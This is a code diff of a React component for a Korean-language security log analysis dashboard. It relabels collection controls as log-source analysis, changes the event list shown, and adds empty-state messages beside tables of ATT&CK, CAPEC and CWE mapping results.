@@ -879,7 +904,7 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
                             void runCollectionByConfigs(
                               [col],
                               col.id,
-                              `[${col.id}] ${col.agentType} 경로 수집`
+                              `[${col.id}] ${col.vendor} ${col.fileFormat.toUpperCase()} 로그 분석`
                             )
                           }
                           className="inline-flex items-center gap-1 px-2.5 py-1 text-[11px] font-semibold rounded bg-blue-600 text-white hover:bg-blue-700 disabled:opacity-60"
@@ -889,13 +914,13 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
                           ) : (
                             <Play className="w-3 h-3" />
                           )}
-                          <span>즉시 수집</span>
+                          <span>즉시 분석</span>
                         </button>
                         <button
                           type="button"
                           onClick={() => openEditForm(col)}
                           className="p-1.5 rounded border border-slate-200 dark:border-slate-700 text-slate-600 dark:text-slate-300 hover:bg-slate-100 dark:hover:bg-slate-800"
-                          title="에이전트·경로 설정 편집"
+                          title="로그 소스·포맷 편집"
                         >
                           <Edit3 className="w-3.5 h-3.5" />
                         </button>
@@ -904,7 +929,7 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
                             type="button"
                             onClick={() => handleDeleteCollector(col.id)}
                             className="p-1.5 rounded border border-slate-200 dark:border-slate-700 text-red-600 dark:text-red-400 hover:bg-red-50 dark:hover:bg-red-950/40"
-                            title="커스텀 수집기 삭제"
+                            title="커스텀 로그 소스 삭제"
                           >
                             <Trash2 className="w-3.5 h-3.5" />
                           </button>
@@ -914,6 +939,15 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
                   </tr>
                 );
               })}
+              {filteredCollectors.length === 0 && (
+                <tr>
+                  <td colSpan={6} className="px-4 py-10 text-center text-xs text-slate-500 dark:text-slate-400">
+                    등록된 로그 소스가 없습니다. 상단에서 로그 파일을 업로드하거나
+                    <span className="font-semibold text-slate-700 dark:text-slate-300"> 새 로그 소스 등록</span>으로
+                    장비별 로그 포맷을 추가하세요.
+                  </td>
+                </tr>
+              )}
             </tbody>
           </table>
         </div>
@@ -921,15 +955,15 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
 
       {/* Mapped Pipeline Output & Batch History */}
       <div className="grid grid-cols-1 xl:grid-cols-12 gap-4 items-start">
-        {/* Mapped Events with Agent & Path Provenance */}
+        {/* Mapped Events */}
         <div className="xl:col-span-8 bg-white dark:bg-slate-900 border border-slate-200 dark:border-slate-800 rounded-lg overflow-hidden">
           <div className="px-4 py-3 border-b border-slate-200 dark:border-slate-800 flex flex-wrap items-center justify-between gap-2">
             <div>
               <h3 className="text-sm font-semibold text-slate-900 dark:text-slate-100">
-                수집·가공 및 ATT&amp;CK · CAPEC · CWE 매핑 결과 ({agentProvenanceEvents.length})
+                최근 로그 분석 및 ATT&amp;CK · CAPEC · CWE 매핑 결과 ({recentMappedEvents.length})
               </h3>
               <p className="text-[11px] text-slate-500 dark:text-slate-400">
-                수집 에이전트와 소스 경로 추적 정보(Provenance)를 포함하여 정규화 및 위험 점수를 산출한 결과입니다.
+                로그 소스·포맷과 자산 가중치를 기준으로 정규화 및 위험 점수를 산출한 결과입니다.
               </p>
             </div>
             <button
@@ -946,7 +980,7 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
             <table className="w-full text-left border-collapse">
               <thead>
                 <tr className="bg-slate-50 dark:bg-slate-800/60 border-b border-slate-200 dark:border-slate-800 text-[11px] font-semibold text-slate-600 dark:text-slate-300">
-                  <th className="py-2.5 px-3 whitespace-nowrap">수집 에이전트 · 소스 경로</th>
+                  <th className="py-2.5 px-3 whitespace-nowrap">로그 소스 · 포맷</th>
                   <th className="py-2.5 px-3 whitespace-nowrap">자산 · IP</th>
                   <th className="py-2.5 px-3 whitespace-nowrap">매핑 결과 (ATT&amp;CK → CAPEC → CWE)</th>
                   <th className="py-2.5 px-3 min-w-[200px]">정규화 로그 · 분석</th>
@@ -954,7 +988,7 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
                 </tr>
               </thead>
               <tbody className="divide-y divide-slate-200 dark:divide-slate-800 text-xs">
-                {agentProvenanceEvents.map((evt) => {
+                {recentMappedEvents.map((evt) => {
                   const asset = MONITORED_ASSETS.find((a) => a.id === evt.assetId);
                   const tactic = ATTACK_TACTICS.find((t) => t.id === evt.tacticId);
                   return (
@@ -968,13 +1002,10 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
                     >
                       <td className="py-3 px-3 space-y-0.5 max-w-[240px]">
                         <div className="font-semibold text-slate-900 dark:text-slate-100 truncate">
-                          {evt.collectorAgent || evt.deviceVendor || evt.deviceCategory}
+                          {evt.deviceVendor || evt.deviceCategory}
                         </div>
-                        <div
-                          className="font-mono text-[10px] text-slate-500 dark:text-slate-400 truncate"
-                          title={evt.sourcePath || `${evt.deviceCategory} · ${evt.sourceType}`}
-                        >
-                          {evt.sourcePath || `${evt.deviceCategory} · ${evt.sourceType}`}
+                        <div className="font-mono text-[10px] text-slate-500 dark:text-slate-400 truncate">
+                          {evt.sourceType} · {evt.connectorId ?? 'manual-upload'}
                         </div>
                         <div className="font-mono text-[10px] text-slate-400 tabular-nums">
                           {evt.timestamp.slice(5, 19).replace('T', ' ')}
@@ -1033,6 +1064,14 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
                     </tr>
                   );
                 })}
+                {recentMappedEvents.length === 0 && (
+                  <tr>
+                    <td colSpan={5} className="px-4 py-10 text-center text-xs text-slate-500 dark:text-slate-400">
+                      아직 분석된 로그가 없습니다. 로그 파일을 업로드하거나 등록된 로그 소스를 분석하면
+                      ATT&amp;CK · CAPEC · CWE 매핑 결과가 여기에 표시됩니다.
+                    </td>
+                  </tr>
+                )}
               </tbody>
             </table>
           </div>
@@ -1060,7 +1099,7 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
                 </div>
                 {b.connectorSummary && (
                   <div className="font-mono text-[11px] text-slate-600 dark:text-slate-300">
-                    에이전트 커넥터: {b.connectorSummary}
+                    로그 소스: {b.connectorSummary}
                   </div>
                 )}
                 <div className="font-mono text-[11px] text-slate-500 dark:text-slate-400 tabular-nums">
@@ -1074,6 +1113,11 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
                 </div>
               </div>
             ))}
+            {batches.length === 0 && (
+              <div className="p-6 text-center text-xs text-slate-500 dark:text-slate-400">
+                분석 배치 이력이 없습니다. 로그 파일을 업로드하면 배치가 생성됩니다.
+              </div>
+            )}
           </div>
         </div>
       </div>
